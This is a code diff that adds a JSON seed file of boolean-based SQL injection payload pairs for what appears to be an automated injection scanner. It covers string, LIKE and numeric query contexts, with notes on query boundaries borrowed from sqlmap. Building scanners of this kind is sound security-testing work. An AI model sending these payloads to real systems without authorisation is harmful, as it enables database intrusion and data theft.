@@ -1,0 +1,15 @@
+{
+  "technique": "boolean",
+  "schemaVersion": "sqli-seed-v1",
+  "note": "TRUE(primary)/FALSE(control) pairs for BooleanBasedOracle. Ported from the old STRING_BOOLEAN_SUFFIXES + NUMERIC_FALLBACK.",
+  "seeds": [
+    { "id": "bool-string-squote", "context": "string", "dbms": "agnostic", "primary": "' AND '1'='1", "control": "' AND '1'='2", "note": "string single-quote" },
+    { "id": "bool-string-dquote", "context": "string", "dbms": "agnostic", "primary": "\" AND \"1\"=\"1", "control": "\" AND \"1\"=\"2", "note": "string double-quote" },
+    { "id": "bool-string-comment", "context": "string", "dbms": "agnostic", "primary": "' AND '1'='1'-- -", "control": "' AND '1'='2'-- -", "note": "with a closing comment" },
+    { "id": "bool-string-squote-or", "context": "string", "dbms": "agnostic", "primary": "' or '1'='1", "control": "' and '1'='2", "note": "single-quote OR (match-all vs one) — suffix appended after the value (fixes the old 1'or seed that was malformed when appended)" },
+    { "id": "bool-string-paren", "context": "string", "dbms": "agnostic", "primary": "') AND ('1'='1", "control": "') AND ('1'='2", "note": "paren boundary: query WHERE (col='v') — error/union already have ')' so boolean needs it too (sqlmap boundary)" },
+    { "id": "bool-like-squote", "context": "string", "dbms": "agnostic", "primary": "%' AND '1'='1'-- -", "control": "%' AND '1'='2'-- -", "note": "LIKE context (search WHERE x LIKE '%v%') — % closes the wildcard, ' closes the string, comment kills the trailing '%'; sqlmap LIKE-single boundary" },
+    { "id": "bool-numeric-and", "context": "numeric", "dbms": "agnostic", "primary": " AND 1=1", "control": " AND 1=2", "note": "numeric no-quote AND — suffix appended after a numeric value (1 AND 1=1 vs 1 AND 1=2); numeric is the most common real-world context, time already had numeric but boolean was missing it" },
+    { "id": "bool-numeric-or", "context": "numeric", "dbms": "agnostic", "primary": " OR 1=1", "control": " OR 1=2", "note": "numeric no-quote OR — all-rows vs one-row differential (sqlmap risk3 OR-based)" }
+  ]
+}
